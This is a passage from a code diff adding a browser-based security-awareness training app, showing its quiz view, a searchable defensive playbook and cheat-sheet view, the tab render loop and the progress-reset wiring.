+            }).join('')}
+          </div>
+
+          <section class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-5 sm:p-6 space-y-4">
+            <div class="flex flex-wrap items-center justify-between gap-2 text-xs">
+              <span class="font-semibold text-[var(--muted-foreground)]">Question ${ui.quizIdx + 1} of ${QUIZ_QUESTIONS.length}</span>
+              <div class="flex items-center gap-1.5">
+                <span class="px-2 py-0.5 rounded border tint-muted">${escapeHtml(q.domain)}</span>
+                <span class="px-2 py-0.5 rounded border tint-primary">${escapeHtml(q.difficulty)}</span>
+              </div>
+            </div>
+
+            <h2 class="text-base sm:text-lg font-semibold leading-snug">${escapeHtml(q.prompt)}</h2>
+
+            <div class="space-y-2">
+              ${q.options.map((opt, idx) => {
+                let cls = 'btn-secondary text-left';
+                if (revealed && idx === q.answer) cls = 'border tint-success text-left';
+                else if (revealed && selected === idx && idx !== q.answer) cls = 'border tint-error text-left';
+                return `
+                  <button type="button" data-qopt="${idx}" ${revealed ? 'disabled' : ''} class="focus-ring ${cls} w-full text-sm px-4 py-3 rounded-lg leading-snug flex items-start gap-2.5">
+                    <span class="font-mono text-xs mt-0.5 shrink-0">${String.fromCharCode(65 + idx)}.</span>
+                    <span>${escapeHtml(opt)}</span>
+                  </button>
+                `;
+              }).join('')}
+            </div>
+
+            ${revealed ? `
+              <div class="text-xs sm:text-sm p-3.5 rounded-lg border ${selected === q.answer ? 'tint-success' : 'tint-warning'} leading-relaxed">
+                <strong>${selected === q.answer ? 'Correct!' : 'Incorrect.'}</strong> ${escapeHtml(q.explain)}
+              </div>
+            ` : ''}
+
+            <div class="flex items-center justify-between pt-2 border-t border-[var(--card-border)]">
+              <button type="button" id="quiz-prev" class="btn-secondary focus-ring text-xs font-medium px-3 py-2 rounded-lg" ${ui.quizIdx === 0 ? 'disabled' : ''}>Previous</button>
+              <div class="flex gap-2">
+                ${answeredCount === QUIZ_QUESTIONS.length ? `<button type="button" id="quiz-summary" class="btn-secondary focus-ring text-xs font-medium px-3 py-2 rounded-lg">View Summary</button>` : ''}
+                <button type="button" id="quiz-next" class="btn-primary focus-ring text-xs font-medium px-4 py-2 rounded-lg inline-flex items-center gap-1.5">
+                  ${ui.quizIdx === QUIZ_QUESTIONS.length - 1 ? 'Finish & Summary' : 'Next'} ${icon('arrow', 13)}
+                </button>
+              </div>
+            </div>
+          </section>
+        </div>
+      `;
+    }
+
+    function bindQuiz() {
+      document.querySelectorAll('[data-qidx]').forEach((b) => {
+        b.addEventListener('click', () => { ui.quizIdx = Number(b.dataset.qidx); ui.quizReview = false; render(); });
+      });
+      document.querySelectorAll('[data-qopt]').forEach((b) => {
+        b.addEventListener('click', () => {
+          const q = QUIZ_QUESTIONS[ui.quizIdx];
+          if (state.quiz.answers[q.id] !== undefined) return;
+          const idx = Number(b.dataset.qopt);
+          state.quiz.answers[q.id] = idx;
+          if (idx === q.answer) addXp(25, `Correct: ${q.domain}`, true);
+          else addXp(0, '', false);
+
+          if (Object.keys(state.quiz.answers).length === QUIZ_QUESTIONS.length) {
+            const correct = QUIZ_QUESTIONS.filter((item) => state.quiz.answers[item.id] === item.answer).length;
+            const pct = Math.round((correct / QUIZ_QUESTIONS.length) * 100);
+            state.quiz.completed = true;
+            state.quiz.bestPct = Math.max(state.quiz.bestPct, pct);
+            saveState();
+          }
+          render();
+        });
+      });
+
+      const prev = document.getElementById('quiz-prev');
+      if (prev) prev.addEventListener('click', () => { ui.quizIdx = Math.max(0, ui.quizIdx - 1); render(); });
+      const next = document.getElementById('quiz-next');
+      if (next) next.addEventListener('click', () => {
+        if (ui.quizIdx >= QUIZ_QUESTIONS.length - 1) ui.quizReview = true;
+        else ui.quizIdx += 1;
+        render();
+      });
+      const sum = document.getElementById('quiz-summary');
+      if (sum) sum.addEventListener('click', () => { ui.quizReview = true; render(); });
+      const retake = document.getElementById('quiz-retake');
+      if (retake) retake.addEventListener('click', () => {
+        state.quiz.answers = {};
+        ui.quizIdx = 0;
+        ui.quizReview = false;
+        saveState();
+        render();
+      });
+    }
+
+    // =========================================================
+    // VIEW 7: PLAYBOOK / CHEAT SHEET
+    // =========================================================
+    function renderPlaybook() {
+      const cats = ['All', ...new Set(PLAYBOOK_ITEMS.map((p) => p.category))];
+      const q = ui.playbookSearch.trim().toLowerCase();
+      const filtered = PLAYBOOK_ITEMS.filter((p) => {
+        if (ui.playbookCat !== 'All' && p.category !== ui.playbookCat) return false;
+        if (q && !`${p.title} ${p.summary} ${p.tag} ${p.snippet}`.toLowerCase().includes(q)) return false;
+        return true;
+      });
+
+      return `
+        <div class="view-enter space-y-4">
+          <div class="flex flex-wrap items-end justify-between gap-3">
+            <div>
+              <h1 class="text-lg sm:text-xl font-semibold tracking-tight">Security Playbook &amp; Cheat Sheet</h1>
+              <p class="text-xs sm:text-sm text-[var(--muted-foreground)]">Concise remediation snippets and defensive baselines for everyday engineering &amp; SOC work.</p>
+            </div>
+            <input id="pb-search" type="search" value="${escapeHtml(ui.playbookSearch)}" placeholder="Search headers, SQLi, Argon2..."
+              class="focus-ring w-full sm:w-64 bg-[var(--card)] border border-[var(--border)] rounded-lg px-3 py-1.5 text-xs sm:text-sm" />
+          </div>
+
+          <div class="tab-strip flex items-center gap-1.5 overflow-x-auto pb-1">
+            ${cats.map((c) => `
+              <button type="button" data-pb-cat="${escapeHtml(c)}" class="focus-ring text-xs px-3 py-1.5 rounded-lg border whitespace-nowrap ${
+                ui.playbookCat === c ? 'border-[var(--primary)] tint-primary font-medium' : 'border-[var(--card-border)] hover-surface'
+              }">${escapeHtml(c)}</button>
+            `).join('')}
+          </div>
+
+          <div class="grid grid-cols-1 md:grid-cols-2 gap-3.5">
+            ${filtered.length ? filtered.map((item, idx) => `
+              <article class="bg-[var(--card)] border border-[var(--border)] rounded-xl p-4 flex flex-col justify-between gap-3">
+                <div class="space-y-1.5">
+                  <div class="flex items-center justify-between gap-2">
+                    <span class="text-xs font-semibold">${escapeHtml(item.title)}</span>
+                    <span class="text-xs px-1.5 py-0.5 rounded border tint-muted shrink-0">${escapeHtml(item.tag)}</span>
+                  </div>
+                  <p class="text-xs text-[var(--muted-foreground)] leading-relaxed">${escapeHtml(item.summary)}</p>
+                </div>
+                <div class="flex items-center gap-2 p-2.5 rounded-lg border border-[var(--card-border)] surface-code">
+                  <code class="text-xs font-mono break-all flex-1">${escapeHtml(item.snippet)}</code>
+                  <button type="button" data-pb-copy="${idx}" class="btn-secondary focus-ring p-1.5 rounded shrink-0" title="Copy snippet" aria-label="Copy snippet">${icon('copy', 12)}</button>
+                </div>
+              </article>
+            `).join('') : `
+              <div class="md:col-span-2 text-center text-sm text-[var(--muted-foreground)] py-10 border border-dashed border-[var(--border)] rounded-xl">No playbook entries match your search.</div>
+            `}
+          </div>
+        </div>
+      `;
+    }
+
+    function bindPlaybook() {
+      const search = document.getElementById('pb-search');
+      if (search) {
+        search.addEventListener('input', () => {
+          ui.playbookSearch = search.value;
+          const pos = search.selectionStart;
+          render();
+          const next = document.getElementById('pb-search');
+          if (next) { next.focus(); try { next.setSelectionRange(pos, pos); } catch {} }
+        });
+      }
+      document.querySelectorAll('[data-pb-cat]').forEach((b) => {
+        b.addEventListener('click', () => { ui.playbookCat = b.dataset.pbCat; render(); });
+      });
+      const q = ui.playbookSearch.trim().toLowerCase();
+      const filtered = PLAYBOOK_ITEMS.filter((p) => {
+        if (ui.playbookCat !== 'All' && p.category !== ui.playbookCat) return false;
+        if (q && !`${p.title} ${p.summary} ${p.tag} ${p.snippet}`.toLowerCase().includes(q)) return false;
+        return true;
+      });
+      document.querySelectorAll('[data-pb-copy]').forEach((b) => {
+        b.addEventListener('click', () => {
+          const item = filtered[Number(b.dataset.pbCopy)];
+          if (item) copyText(item.snippet, `Copied: ${item.title}`);
+        });
+      });
+    }
+
+    // =========================================================
+    // MAIN RENDER LOOP
+    // =========================================================
+    function render() {
+      updateHeader();
+      renderNav();
+      const main = document.getElementById('main-content');
+      switch (ui.tab) {
+        case 'overview': main.innerHTML = renderOverview(); bindOverview(); break;
+        case 'phishing': main.innerHTML = renderPhishing(); bindPhishing(); break;
+        case 'auth': main.innerHTML = renderAuth(); bindAuth(); break;
+        case 'owasp': main.innerHTML = renderOwasp(); bindOwasp(); break;
+        case 'siem': main.innerHTML = renderSiem(); bindSiem(); break;
+        case 'quiz': main.innerHTML = renderQuiz(); bindQuiz(); break;
+        case 'playbook': main.innerHTML = renderPlaybook(); bindPlaybook(); break;
+        default: main.innerHTML = renderOverview(); bindOverview();
+      }
+    }
+
+    // Confirm modal wiring
+    document.getElementById('confirm-cancel').addEventListener('click', () => {
+      const m = document.getElementById('confirm-modal');
+      m.classList.add('hidden');
+      m.classList.remove('flex');
+    });
+    document.getElementById('confirm-ok').addEventListener('click', () => {
+      state = defaultState();
+      ui.dailyChoice = null;
+      ui.phishDraftClues = {};
+      ui.sqliResult = null;
+      ui.xssResult = null;
+      ui.idorResult = null;
+      ui.secretSelectedLines = [];
+      ui.secretChecked = false;
+      ui.siemContainOrder = [];
+      ui.siemContainFeedback = null;
+      ui.mfaFeedback = null;
+      ui.quizIdx = 0;
+      ui.quizReview = false;
+      saveState();
+      const m = document.getElementById('confirm-modal');
+      m.classList.add('hidden');
+      m.classList.remove('flex');
+      showToast('All training progress reset.', 'info');
+      render();
+    });
+
+    // Boot
+    ui.pwGenerated = generatePassphrase();
+    render();
+  })();
+  </script>
+</body>
+</html>
